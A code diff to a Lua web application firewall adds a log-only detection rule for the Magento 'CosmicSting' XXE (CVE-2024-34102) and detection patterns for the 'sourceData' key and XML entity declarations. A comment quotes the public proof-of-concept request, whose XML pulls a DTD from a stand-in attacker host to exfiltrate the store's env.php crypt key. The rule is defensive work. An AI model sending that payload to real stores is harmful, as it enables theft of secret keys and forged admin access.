@@ -6064,7 +6064,8 @@ do -- rules 10027 / 10028: locals scoped (the file is near the 200-local cap)
   -- token followed (after blanks) by `:`. Strings are walked whole, so a key
   -- spelled inside a string VALUE is not one. A token cut by the body cap ends
   -- the walk.
-  local function json_keys_hit(body, seen)
+  local function json_keys_hit(body, seen, mark)
+    mark = mark or mmark
     local i, n = 1, #body
     while true do
       local q = body:find('"', i, true)
@@ -6077,7 +6078,7 @@ do -- rules 10027 / 10028: locals scoped (the file is near the 200-local cap)
       end
       local after = body:find("[^ \t\r\n]", j + 1)
       if after and body:sub(after, after) == ":"
-         and mmark(seen, util.json_unescape_ascii(body:sub(q + 1, j - 1))) then
+         and mark(seen, util.json_unescape_ascii(body:sub(q + 1, j - 1))) then
         return true
       end
       i = j + 1
@@ -6087,12 +6088,13 @@ do -- rules 10027 / 10028: locals scoped (the file is near the 200-local cap)
 
   -- Element names (namespace prefix dropped) and the attribute names inside
   -- each tag of an XML body; text between tags is not read.
-  local function xml_names_hit(body, seen)
+  local function xml_names_hit(body, seen, mark)
+    mark = mark or mmark
     for tag in lower(body):gmatch("<([^<>]*)") do
       local name = tag:match("^%s*/?%s*([%w_%.:%-]+)")
-      if name and mmark(seen, name:match("([^:]*)$")) then return true end
+      if name and mark(seen, name:match("([^:]*)$")) then return true end
       for attr in tag:gmatch("%s([%w_%.:%-]+)%s*=") do
-        if mmark(seen, attr:match("([^:]*)$")) then return true end
+        if mark(seen, attr:match("([^:]*)$")) then return true end
       end
     end
     return false
@@ -6104,12 +6106,13 @@ do -- rules 10027 / 10028: locals scoped (the file is near the 200-local cap)
   -- counts, more than PHP registers (it drops text after a `]` that no `[`
   -- follows, and nests 64 levels): a superset, so no spelling PHP reads is
   -- missed.
-  local function form_keys_hit(method, args, body, headers, seen)
+  local function form_keys_hit(method, args, body, headers, seen, mark)
+    mark = mark or mmark
     local hit = false
     each_request_field(method, args, body, headers, function(k)
       if hit then return end
       for key in k:gmatch("%[([^%]]*)%]") do
-        if mmark(seen, key) then hit = true; return end
+        if mark(seen, key) then hit = true; return end
       end
     end)
     return hit
@@ -6346,6 +6349,66 @@ do -- rules 10027 / 10028: locals scoped (the file is near the 200-local cap)
     local c = polyshell_ctx(memo, uri, raw_uri, method, args, body, headers)
     if not c or c.cartsave then return nil end
     if names_scan(memo, c.kind, method, args, c.body, headers, c.media) then return "FILE_INFO_ELSEWHERE" end
+    return nil
+  end
+
+  -- Rule 10038 (logonly burn-in) — CVE-2024-34102 "CosmicSting", Magento
+  -- Open Source / Adobe Commerce <= 2.4.7 (and every 2.3.x) unauthenticated
+  -- XXE through nested deserialization (APSB24-40, fixed 2024-06-11 in
+  -- 2.4.7-p1 / 2.4.6-p6 / 2.4.5-p8 / 2.4.4-p9; 2.3.x gets nothing). Sources:
+  -- the Assetnote write-up (now slcyber.io/research/why-nested-
+  -- deserialization-is-harmful-magento-xxe-cve-2024-34102, read 2026-12-05)
+  -- and spacewasp/public_docs CVE-2024-34102.md (same day). Never from
+  -- memory: the endpoint, the key chain and the mitigation below are theirs.
+  --
+  -- ServiceInputProcessor builds a web API argument's object from the input
+  -- array, and before the fix it also filled CONSTRUCTOR parameters from it,
+  -- recursively. The PoC: POST /rest/all/V1/guest-carts/<any>/estimate-
+  -- shipping-methods (anonymous) with
+  --   {"address":{"totalsReader":{"collectorList":{"totalCollector":
+  --     {"sourceData":{"data":"<?xml …<!DOCTYPE r [<!ENTITY % sp SYSTEM
+  --       \"http://attacker/dtd.xml\">%sp; …]>…","options":16}}}}}}
+  -- `sourceData` is the constructor parameter that becomes a
+  -- Magento\Framework\Simplexml\Element (a SimpleXMLElement): the XML, with
+  -- entity loading on, reads a remote DTD that exfiltrates app/etc/env.php
+  -- (the crypt key, which signs admin JWTs). The chain is one of many (the
+  -- write-ups' own carts/mine example goes through `address` too), but every
+  -- variant ends at a SimpleXMLElement's `sourceData`, which is why Sansec's
+  -- emergency fix blocked that key in the input (spacewasp: the first fix,
+  -- on `dataIsURL`, was bypassed). 2.3.x is EOL and runs on the fleet
+  -- (mars, orion, virgo: 2.2.6 .. 2.3.7), so the edge is its only fix.
+  --
+  -- Tags, on a web API call (REST by a write method, SOAP by any), as Magento
+  -- reads the names (every `_` dropped, case ignored; JSON keys
+  -- \u-unescaped, XML element / attribute names, query / form bracket keys):
+  --   SOURCE_DATA   a `sourceData` key anywhere in the input.
+  --   XML_ENTITY    a REST JSON body that, unescaped as json_decode does,
+  --                 carries an XML entity declaration (`<!ENTITY`) in a
+  --                 value: the XXE itself, whatever the key chain. Not
+  --                 `<!DOCTYPE` alone (an HTML page saved through the CMS
+  --                 API starts with one). SOAP's own envelope entities are
+  --                 10028's (XML_ENTITY on a cart service), not this rule's.
+  -- Logonly first (CLAUDE.md: never straight to block): a Magento extension's
+  -- own API can name a field source_data, and a 7-day read of the fleet must
+  -- show none before a promotion.
+  local function cosmic_mark(seen, name)
+    if (lower(name):gsub("_", "")) == "sourcedata" then seen.sd = true; return true end
+    return false
+  end
+  function _M.detect_cve_magento_cosmicsting(uri, raw_uri, method, args, body, headers, body_unread, memo)
+    if body_unread then return nil end
+    local c = polyshell_ctx(memo, uri, raw_uri, method, args, body, headers)
+    if not c then return nil end
+    local seen = {}
+    if ((c.kind == "soap" or has(c.media, "xml")) and xml_names_hit(c.body, seen, cosmic_mark))
+       or (has(c.media, "json") and json_keys_hit(c.body, seen, cosmic_mark))
+       or form_keys_hit(c.write and method or "get", args, c.body, headers, seen, cosmic_mark) then
+      return "SOURCE_DATA"
+    end
+    if c.kind == "rest" and has(c.media, "json") and c.body ~= ""
+       and lower(util.json_unescape_ascii(c.body)):find("<!entity", 1, true) then
+      return "XML_ENTITY"
+    end
     return nil
   end
 end
